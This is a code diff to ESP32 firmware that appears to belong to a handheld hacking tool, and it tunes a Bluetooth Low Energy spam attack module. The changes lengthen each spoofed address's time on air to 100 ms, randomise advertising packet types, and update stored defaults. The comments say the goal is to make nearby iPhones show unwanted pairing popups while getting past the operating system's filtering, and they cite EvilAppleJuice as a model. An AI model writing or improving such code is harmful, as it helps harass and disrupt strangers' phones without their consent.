@@ -656,21 +656,22 @@ struct BleSpamAttackOption {
     const char *label;
 };
 
-// One advertising event per address. The BLE floor is 20 ms, but the first
-// event leaves as soon as advertising starts, so the dwell can be far shorter:
-// 5 ms per address is what upstream shipped and gives ~200 address rotations a
-// second instead of 25. The dwell must only be long enough for
-// ble_gap_adv_start() to hand the packet to the controller.
-#define BLE_SPAM_DEFAULT_ADV_MS 5
+// One address must stay on air long enough for the controller to repeat the
+// advertisement. At the 20 ms BLE floor, 100 ms gives ~5 identical packets per
+// address; the working ESP32 reference (EvilAppleJuice) uses exactly this dwell,
+// and iOS needs to see the same address more than once before it raises a
+// pairing popup. Upstream's 5 ms sent one packet per address, which scanners
+// almost always miss.
+#define BLE_SPAM_DEFAULT_ADV_MS 100
 #define BLE_SPAM_DEFAULT_GAP_MS 0
 // Below this the stop/start pair itself becomes the bottleneck and the host is
 // hammered with more teardown than it can drain.
 #define BLE_SPAM_MIN_ADV_MS 2
 
 struct BleSpamConfig {
-    // adv_ms is how long one address stays on air. It must leave room for at
-    // least one advertising event (20 ms BLE floor) or nothing is transmitted,
-    // which is what the old 5 ms default did. gap_ms then separates addresses.
+    // adv_ms is how long one address stays on air. It must cover several
+    // advertising events (20 ms BLE floor) so the same address is seen more
+    // than once; 100 ms yields ~5 packets. gap_ms then separates addresses.
     uint32_t adv_ms = BLE_SPAM_DEFAULT_ADV_MS;
     uint32_t gap_ms = BLE_SPAM_DEFAULT_GAP_MS;
     BleSpamTxPower tx_power = BLE_SPAM_TX_MAX;
@@ -890,11 +891,11 @@ static BleSpamConfig bleSpamLoadConfig() {
     Preferences prefs;
     if (prefs.begin("ble_spam", false)) {
         uint8_t tx_init = prefs.getUChar("tx_init", 0);
-        // Bump this key whenever the defaults change meaningfully. Version 3 is
-        // the 5 ms dwell: version 2 devices still hold the old 40 ms adv_ms in
+        // Bump this key whenever the defaults change meaningfully. Version 4 is
+        // the 100 ms dwell: version 3 devices still hold the old 5 ms adv_ms in
         // NVS, and because that version number matched they kept loading it —
         // which is exactly why the spam stayed slow after the fix shipped.
-        if (tx_init < 3) {
+        if (tx_init < 4) {
             config.adv_ms = BLE_SPAM_DEFAULT_ADV_MS;
             config.gap_ms = BLE_SPAM_DEFAULT_GAP_MS;
             config.mac_rand_mode = BLE_SPAM_MAC_EVERY_PACKET;
@@ -903,7 +904,7 @@ static BleSpamConfig bleSpamLoadConfig() {
             prefs.putUInt("gap_ms", config.gap_ms);
             prefs.putUChar("mac_rand", static_cast<uint8_t>(config.mac_rand_mode));
             prefs.putUChar("tx_power", static_cast<uint8_t>(config.tx_power));
-            prefs.putUChar("tx_init", 3);
+            prefs.putUChar("tx_init", 4);
         } else {
             config.adv_ms = bleSpamClampMs(prefs.getUInt("adv_ms", config.adv_ms), BLE_SPAM_MIN_ADV_MS);
             // gap_ms legitimately allows 0 (back-to-back rotations). The default
@@ -930,7 +931,7 @@ static void bleSpamSaveConfig(const BleSpamConfig &config) {
         // Must match the version bleSpamLoadConfig() compares against. Writing a
         // stale number here made every save look like a first boot, so the next
         // load threw the user's adv_ms/gap_ms/tx_power away and re-seeded.
-        prefs.putUChar("tx_init", 3);
+        prefs.putUChar("tx_init", 4);
         prefs.end();
     }
 #endif
@@ -1783,6 +1784,16 @@ bleSpamSendTick(BleSpamRunState &state, const BleSpamConfig &config, const BleSp
             return;
         }
 
+        // Rotate the legacy PDU types like the working ESP32 reference
+        // (EvilAppleJuice): iOS raises Continuity popups from ADV_IND,
+        // ADV_SCAN_IND and ADV_NONCONN_IND alike, and pinning one type is the
+        // easiest thing for the OS to filter. setAdvertisementData() below
+        // replaces the raw payload, so the Flags element these setters touch is
+        // never prepended to the 31-byte packet.
+        uint8_t pdu = esp_random() % 3;
+        pAdvertising->setConnectableMode(pdu == 0 ? BLE_GAP_CONN_MODE_UND : BLE_GAP_CONN_MODE_NON);
+        pAdvertising->setDiscoverableMode(pdu == 2 ? BLE_GAP_DISC_MODE_NON : BLE_GAP_DISC_MODE_GEN);
+
         if (!pAdvertising->setAdvertisementData(*advertisementData)) {
             // Without advancing the timer this returns to the same tick every
             // millisecond and hammers the NimBLE host instead of backing off.
@@ -1795,13 +1806,11 @@ bleSpamSendTick(BleSpamRunState &state, const BleSpamConfig &config, const BleSp
         }
 
         // adv_ms is the DWELL time for one address and the advertising interval
-        // is the BLE floor (0x20 = 20 ms). The controller emits the first
-        // advertising event as soon as ble_gap_adv_start() returns — it does not
-        // wait one interval — so a dwell well below 20 ms still puts a packet on
-        // air and the next address follows almost immediately. Upstream shipped
-        // adv_ms = 5, and that is why the original build felt fast: one packet
-        // per 5 ms instead of one per 40. Anything at or above one interval just
-        // re-sends the same address and wastes the rotation.
+        // is the BLE floor (0x20 = 20 ms). The controller repeats the packet on
+        // that interval, so the dwell must span several events: 100 ms gives
+        // ~5 identical packets per address, which is what iOS needs before it
+        // shows a pairing popup. At 5 ms only one packet went out per address
+        // and scanners missed almost all of it.
         const uint16_t interval625 = 0x20; // 20 ms
         pAdvertising->setMinInterval(interval625);
         pAdvertising->setMaxInterval(interval625);
@@ -1829,10 +1838,10 @@ bleSpamSendTick(BleSpamRunState &state, const BleSpamConfig &config, const BleSp
             return;
         }
 
-        // One packet per MAC, the way the Flipper Zero app does it: after the
-        // payload has been on air for adv_ms, stop and let the next tick pick a
-        // fresh address. Advertising continuously from one address is exactly
-        // what iOS/Android start ignoring (~1 s), so the popup never appeared.
+        // Keep the address on air for the full dwell so the controller can
+        // repeat it, then stop and let the next tick pick a fresh address.
+        // Advertising one address continuously is what iOS/Android start
+        // ignoring (~1 s), so rotation still matters.
         state.adv_active = true;
         state.adv_stop_ms = now + config.adv_ms;
         state.next_send_ms = now + config.adv_ms + config.gap_ms;
@@ -2053,7 +2062,7 @@ static void bleSpamRenderRunningScreen(
         snprintf(buf, sizeof(buf), "Sent:   %06lu", (unsigned long)displaySent);
         tft.drawString(buf, 12, statsY + 2, 1);
 
-        snprintf(buf, sizeof(buf), "Pkt/s:  %.1f", displayPkt);
+        snprintf(buf, sizeof(buf), "MAC/s:  %.1f", displayPkt);
         tft.drawString(buf, 12, statsY + rowH + 2, 1);
     }
 
@@ -2080,7 +2089,7 @@ static bool bleSpamStoppedPrompt(const BleSpamSelection &selection, uint32_t sen
 
                 tft.setTextSize(FP);
                 char buf[32];
-                snprintf(buf, sizeof(buf), "Sent: %06lu  Pkt/s: 0.0", (unsigned long)sentCount);
+                snprintf(buf, sizeof(buf), "Sent: %06lu  MAC/s: 0.0", (unsigned long)sentCount);
                 int statsY = BORDER_PAD_Y + FM * LH + 8;
                 tft.fillRect(10, statsY, tftWidth - 20, FP * LH + 6, bruceConfig.bgColor);
                 tft.drawString(buf, 12, statsY + 2, 1);
@@ -2174,7 +2183,7 @@ static void bleSpamRunScreen(const BleSpamSelection &selection, BleSpamConfig &c
                 // publishes to the global options vector, so without this the
                 // only way to confirm spam is running was to watch the panel.
                 Serial.printf(
-                    "[SPAM] sent=%u active=%d pps=%.0f heap=%u dma=%u\n",
+                    "[SPAM] sent=%u active=%d macps=%.0f heap=%u dma=%u\n",
                     (unsigned)runState.sent_count,
                     pAdvertising && pAdvertising->isAdvertising() ? 1 : 0,
                     (double)runState.pkt_s,
